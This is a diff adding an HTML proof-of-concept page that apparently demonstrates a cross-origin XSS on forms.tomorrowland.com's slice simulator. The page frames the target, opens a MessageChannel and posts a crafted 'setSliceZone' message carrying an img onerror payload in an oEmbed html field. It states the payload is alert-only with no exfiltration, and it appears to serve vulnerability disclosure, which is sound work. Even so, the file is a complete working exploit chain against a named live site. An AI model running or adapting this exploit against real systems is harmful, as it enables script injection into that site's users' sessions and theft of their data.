@@ -1,0 +1,79 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>PoC loader (alert variant) — cross-origin setSliceZone XSS on forms.tomorrowland.com</title>
+<style>
+  body { font-family: system-ui, sans-serif; margin: 16px; }
+  iframe { width: 1200px; height: 700px; border: 1px solid #999; }
+</style>
+</head>
+<body>
+<h2>PoC (alert variant) — <code>alert(document.domain)</code> on <code>forms.tomorrowland.com</code></h2>
+<p>Payload: <code>&lt;img src="data:," onerror="alert(document.domain)"&gt;</code> —
+   self-dismissing demo dialog only. No exfiltration, no network callbacks, no cookie access.</p>
+<iframe id="victim" src="https://forms.tomorrowland.com/slice-simulator"></iframe>
+<script>
+'use strict';
+
+const SLICES = [
+  {
+    id: 'poc1',
+    slice_type: 'text_block',
+    variation: 'default',
+    primary: {
+      text: [
+        {
+          type: 'embed',
+          oembed: {
+            embed_url: 'https://poc.invalid/',
+            type: 'rich',
+            provider_name: 'poc',
+            html: '<img src="data:," onerror="alert(document.domain)">'
+          }
+        }
+      ]
+    },
+    items: []
+  }
+];
+
+let port1 = null;
+let setZoneSent = false;
+let armTimer = null;
+const victim = document.getElementById('victim');
+
+function log(...args) { console.log('[poc]', ...args); }
+
+victim.addEventListener('load', () => { log('victim loaded'); setTimeout(connect, 4000); });
+
+function connect() {
+  const ch = new MessageChannel();
+  port1 = ch.port1;
+  port1.onmessage = (ev) => { log('port1:', ev.data); armSetSliceZone(); };
+  port1.start();
+  victim.contentWindow.postMessage({ type: 'connect', requestID: 'tmlz1', data: {} }, '*', [ch.port2]);
+  log('connect sent');
+  setTimeout(() => { if (!setZoneSent) { log('fallback: firing setSliceZone'); fire(); } }, 5000);
+}
+
+window.addEventListener('message', (ev) => {
+  if (ev.source !== victim.contentWindow) return;
+  log('window msg from simulator:', ev.data);
+  armSetSliceZone();
+});
+
+function armSetSliceZone() {
+  if (setZoneSent || armTimer) return;
+  armTimer = setTimeout(fire, 300);
+}
+
+function fire() {
+  if (!port1 || setZoneSent) return;
+  setZoneSent = true;
+  port1.postMessage({ requestID: 'tmlz2', type: 'setSliceZone', data: SLICES });
+  log('setSliceZone sent');
+}
+</script>
+</body>
+</html>
